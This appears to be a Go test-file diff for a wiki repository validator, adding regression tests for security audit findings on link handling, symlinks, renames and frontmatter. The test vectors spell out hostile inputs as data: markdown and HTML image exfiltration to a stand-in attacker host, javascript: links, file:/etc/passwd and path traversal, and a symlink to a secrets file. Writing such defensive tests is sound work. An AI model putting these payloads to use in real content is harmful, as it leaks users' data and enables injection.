@@ -125,6 +125,13 @@ func TestClassifyAndResolveAndRelativeLinks(t *testing.T) {
 		"data:text/html,<script>",
 		"vbscript:msgbox(1)",
 		"ftp://example.org/file",
+		"file:/etc/passwd",
+		"blob:https://example.org/550e8400",
+		"tel:+15551234567",
+		"about:blank",
+		"http:relative-no-slashes",
+		"https://example.org/evil\x07bell",
+		"../entities/colon:name.md",
 		`..\entities\pg.md`,
 		"/etc/passwd",
 		"../../../etc/passwd",
@@ -374,6 +381,12 @@ func TestRenamePageRewritesTablesFragmentsAndSources(t *testing.T) {
 	if !strings.Contains(string(newBytes), "[Self](new-topic.md#top)") {
 		t.Fatalf("expected rewritten self link, got:\n%s", newBytes)
 	}
+	if !strings.Contains(string(newBytes), "type: hub\n") {
+		t.Fatalf("expected cross-dir rename to update frontmatter type to hub, got:\n%s", newBytes)
+	}
+	if diags, verr := ValidateRepo(repo, "", pol); verr != nil || HasErrors(diags) {
+		t.Fatalf("expected post-rename repo to pass ValidateRepo cleanly, got diags=%+v err=%v", diags, verr)
+	}
 
 	// Verify GFM table cell link & fragment updated, inline code left untouched.
 	otherUpdated, err := os.ReadFile(filepath.Join(repo, "wiki/entities/other.md"))
@@ -498,5 +511,154 @@ func TestParserScannerAndValidationEdgeCases(t *testing.T) {
 	}, "# A Src\n\nSee [Raw](../../raw/2026/12/good.md).\n"))
 	if _, err := RenamePage(repo, "wiki/concepts/a-src.md", "wiki/concepts/b-dst.md", schema.DefaultPolicy()); err != nil {
 		t.Fatalf("same-dir rename failed: %v", err)
+	}
+}
+
+func TestCritiqueM1AuditRegressions(t *testing.T) {
+	pol := schema.DefaultPolicy()
+
+	// 1. M1-P0-1: <x ![exfil]... >, reference-style images ![exfil][1], and raw HTML <img>/<div> must all fail T1-LINKS.
+	vectors := []struct {
+		name string
+		body string
+	}{
+		{"fake-tag-differential", "# V\n\n<x ![exfil](https://attacker.tld/leak.png) [xss](javascript:alert(1)) [trav](../../../etc/passwd) >\n"},
+		{"reference-image", "# V\n\n![exfil][1]\n\n[1]: https://attacker.tld/?secret=leaked\n"},
+		{"shortcut-image", "# V\n\n![exfil]\n\n[exfil]: https://attacker.tld/s.png\n"},
+		{"internal-md-image", "# V\n\n![bad](../concepts/other.md)\n"},
+		{"raw-html-inline-img", "# V\n\nHello <img src=\"https://attacker.tld/b.png\"> world.\n"},
+		{"raw-html-block", "# V\n\n<div>\n<img src=\"https://attacker.tld/b.png\">\n</div>\n"},
+		{"single-slash-file-scheme", "# V\n\n[passwd](file:/etc/passwd)\n"},
+	}
+	for _, tc := range vectors {
+		t.Run(tc.name, func(t *testing.T) {
+			repo := t.TempDir()
+			writeFile(t, repo, "raw/2026/12/src.md", []byte("---\ningested_at: 2026-12-30T10:00:00Z\nsubmitted_by: owner\ntitle: Src\ntrust_level: owner_trusted\n---\n"))
+			writeFile(t, repo, "wiki/concepts/v.md", makeWikiPage(t, WikiFrontmatter{
+				Aliases: []string{}, Created: "2026-12-30", Sources: []string{"../../raw/2026/12/src.md"},
+				Status: "active", Summary: "S", Tags: []string{"sec"}, Title: "V", Type: "concept", Updated: "2026-12-30",
+			}, tc.body))
+			diags, err := ValidateRepo(repo, "", pol)
+			if err != nil {
+				t.Fatal(err)
+			}
+			if !HasErrors(diags) || diags[0].RuleID != "T1-LINKS" {
+				t.Fatalf("vector %s bypassed T1-LINKS: diags=%+v", tc.name, diags)
+			}
+		})
+	}
+
+	// Valid email & HTTPS autolinks pass T1-LINKS.
+	{
+		repo := t.TempDir()
+		writeFile(t, repo, "wiki/concepts/auto.md", makeWikiPage(t, WikiFrontmatter{
+			Aliases: []string{}, Created: "2026-12-30", Sources: []string{},
+			Status: "stub", Summary: "Autolinks", Tags: []string{"sec"}, Title: "Auto", Type: "concept", Updated: "2026-12-30",
+		}, "# Auto\n\nContact <ops@example.org> or <https://example.org/docs>.\n"))
+		diags, err := ValidateRepo(repo, "", pol)
+		if err != nil || HasErrors(diags) {
+			t.Fatalf("expected valid autolinks to pass, got %+v (%v)", diags, err)
+		}
+		// Cross-directory rename on a stub page (sources: []) must still update type: hub.
+		if _, err := RenamePage(repo, "wiki/concepts/auto.md", "wiki/hubs/auto.md", pol); err != nil {
+			t.Fatalf("stub cross-dir rename failed: %v", err)
+		}
+		if diags, err := ValidateRepo(repo, "", pol); err != nil || HasErrors(diags) {
+			t.Fatalf("expected renamed stub hub to pass directory<->type check, got %+v (%v)", diags, err)
+		}
+	}
+
+	// 2. M1-P1-2: Directory <-> frontmatter type mismatch fails T1-FM-SCHEMA.
+	{
+		repo := t.TempDir()
+		writeFile(t, repo, "wiki/hubs/mismatch.md", makeWikiPage(t, WikiFrontmatter{
+			Aliases: []string{}, Created: "2026-12-30", Sources: []string{},
+			Status: "stub", Summary: "Wrong type", Tags: []string{"t"}, Title: "Mismatch", Type: "concept", Updated: "2026-12-30",
+		}, "# Mismatch\n"))
+		diags, err := ValidateRepo(repo, "", pol)
+		if err != nil || !HasErrors(diags) || diags[0].RuleID != "T1-FM-SCHEMA" {
+			t.Fatalf("expected T1-FM-SCHEMA on dir/type mismatch, got %+v (%v)", diags, err)
+		}
+	}
+
+	// 3. M1-P0-3: Symlinked .md file is rejected with T1-PATH by ValidateRepo and RenamePage without following target.
+	{
+		repo := t.TempDir()
+		secret := filepath.Join(t.TempDir(), "secret.env")
+		_ = os.WriteFile(secret, []byte("SECRET=1\n"), 0o600)
+		writeFile(t, repo, "wiki/concepts/real.md", makeWikiPage(t, WikiFrontmatter{
+			Aliases: []string{}, Created: "2026-12-30", Sources: []string{},
+			Status: "stub", Summary: "Real", Tags: []string{"t"}, Title: "Real", Type: "concept", Updated: "2026-12-30",
+		}, "# Real\n"))
+		symPath := filepath.Join(repo, "wiki/concepts/leak.md")
+		if err := os.Symlink(secret, symPath); err != nil {
+			t.Skipf("symlink unsupported: %v", err)
+		}
+		diags, err := ValidateRepo(repo, "", pol)
+		if err != nil || !HasErrors(diags) {
+			t.Fatalf("expected T1-PATH error on symlink, got %+v (%v)", diags, err)
+		}
+		foundT1Path := false
+		for _, d := range diags {
+			if d.RuleID == "T1-PATH" && d.Path == "wiki/concepts/leak.md" {
+				foundT1Path = true
+			}
+		}
+		if !foundT1Path {
+			t.Fatalf("expected T1-PATH on wiki/concepts/leak.md, got %+v", diags)
+		}
+		if _, err := RenamePage(repo, "wiki/concepts/leak.md", "wiki/concepts/moved.md", pol); err == nil {
+			t.Fatal("expected RenamePage to reject symlink source")
+		}
+		if _, err := RenamePage(repo, "wiki/concepts/real.md", "wiki/concepts/moved.md", pol); err == nil {
+			t.Fatal("expected RenamePage to abort when repo contains symlink")
+		}
+	}
+
+	// 4. M1-P1-3: T1-DELETE rejects missing OriginalSources when deleted file is already absent from disk.
+	{
+		repo := t.TempDir()
+		writeFile(t, repo, "wiki/concepts/survivor.md", makeWikiPage(t, WikiFrontmatter{
+			Aliases: []string{}, Created: "2026-12-30", Sources: []string{},
+			Status: "stub", Summary: "Survivor", Tags: []string{"t"}, Title: "Survivor", Type: "concept", Updated: "2026-12-30",
+		}, "# Survivor\n"))
+		diags, err := ValidateWorktreeChanges(ValidateChangesOpts{
+			RepoRoot: repo,
+			Policy:   pol,
+			Deleted: []DeleteCheck{
+				{Path: "wiki/concepts/already-deleted.md", ReplacedByPaths: []string{"wiki/concepts/survivor.md"}},
+			},
+		})
+		if err != nil || !HasErrors(diags) || diags[0].RuleID != "T1-DELETE" {
+			t.Fatalf("expected T1-DELETE when OriginalSources is nil for already-deleted file, got %+v (%v)", diags, err)
+		}
+		// Explicit empty OriginalSources: []string{} (verified pre-delete stub) succeeds.
+		diagsOK, err := ValidateWorktreeChanges(ValidateChangesOpts{
+			RepoRoot: repo,
+			Policy:   pol,
+			Deleted: []DeleteCheck{
+				{Path: "wiki/concepts/already-deleted.md", ReplacedByPaths: []string{"wiki/concepts/survivor.md"}, OriginalSources: []string{}},
+			},
+		})
+		if err != nil || HasErrors(diagsOK) {
+			t.Fatalf("expected verified empty OriginalSources to pass, got %+v (%v)", diagsOK, err)
+		}
+	}
+
+	// 5. M1-P2-2: Raw path format, invalid RFC3339 ingested_at, and dangling blob_mime without blob_sha256.
+	{
+		repo := t.TempDir()
+		writeFile(t, repo, "raw/flat.md", []byte("---\nblob_mime: application/pdf\ningested_at: not-a-timestamp\nsubmitted_by: owner\ntitle: Raw\ntrust_level: owner_trusted\n---\n"))
+		diags, err := ValidateRepo(repo, "", pol)
+		if err != nil {
+			t.Fatal(err)
+		}
+		got := map[string]bool{}
+		for _, d := range diags {
+			got[d.RuleID] = true
+		}
+		if !got["T1-PATH"] || !got["T1-FM-SCHEMA"] || !got["T1-RAW-BLOB"] {
+			t.Fatalf("expected T1-PATH, T1-FM-SCHEMA, and T1-RAW-BLOB on bad raw file, got %+v", diags)
+		}
 	}
 }
